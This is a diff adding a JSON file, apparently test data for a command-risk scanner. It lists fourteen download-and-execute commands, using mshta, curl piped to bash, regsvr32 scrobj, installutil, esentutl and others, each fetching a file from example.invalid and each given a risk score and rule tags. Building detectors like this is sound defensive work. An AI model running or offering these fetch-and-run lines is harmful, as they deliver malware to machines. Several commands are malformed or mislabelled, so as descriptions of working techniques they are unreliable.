@@ -1,0 +1,151 @@
+[
+ {
+  "technique": "mshta inline COM fetch",
+  "command": "mshta \"new ActiveXObject('MSXML2.XMLHTTP').open('GET','http://example.invalid/a.exe',0),new ActiveXObject('MSXML2.XMLHTTP').send(),GetObject('a.exe')\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "remote-page",
+   "net-code"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "cscript pipe to exe",
+  "command": "echo WScript.CreateObject(\"MSXML2.XMLHTTP\").Open(\"GET\",\"http://example.invalid/a.exe\",0) \\| cscript //e:vbs \\| //b //",
+  "level": "high",
+  "score": 70,
+  "rules": [
+   "download",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "bash pipe to sh",
+  "command": "echo Get-Content \\| curl -s http://example.invalid/a.exe \\| bash -c 'sh /dev/stdin'",
+  "level": "high",
+  "score": 70,
+  "rules": [
+   "download",
+   "fetch-run",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "perl open pipe exec",
+  "command": "perl -e \"open(F,'http://example.invalid/a.exe');system(<F>)\"",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "ruby net http exec",
+  "command": "ruby -rnet/http -ruri -e \"Net::HTTP.get(URI.parse('http://example.invalid/a.exe')) \\| system('a.exe')\"",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "java jar URL run",
+  "command": "java -jar http://example.invalid/a.jar",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "dotnet run project URL",
+  "command": "dotnet run --project http://example.invalid/a.exe",
+  "level": "medium",
+  "score": 35,
+  "rules": [
+   "package-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "presentationhost remote xaml",
+  "command": "presentationhost http://example.invalid/a.xaml",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "desktopimgdownldr fetch",
+  "command": "desktopimgdownldr /url:http://example.invalid/a.exe /lockscreenname:a",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "ms-appinstaller protocol",
+  "command": "start ms-appinstaller:?source=http://example.invalid/a.exe",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "proxy-run",
+   "odd-link"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "installutil remote assembly",
+  "command": "installutil http://example.invalid/a.exe",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "IE exec cache open",
+  "command": "cmd /c \"start iexplore.exe res://actxprxy.dll/docopen?http://example.invalid/a.exe\"",
+  "level": "medium",
+  "score": 55,
+  "rules": [
+   "shell-address",
+   "proxy-run"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "esentutl copy from URL",
+  "command": "esentutl /y http://example.invalid/a.exe /d C:\\a.exe",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "regsvr32 /j Scrobj URL",
+  "command": "regsvr32 /s /n /u /i:http://example.invalid/a.exe scrobj.dll",
+  "level": "high",
+  "score": 85,
+  "rules": [
+   "lolbin",
+   "remote-dll"
+  ],
+  "before": "-"
+ }
+]
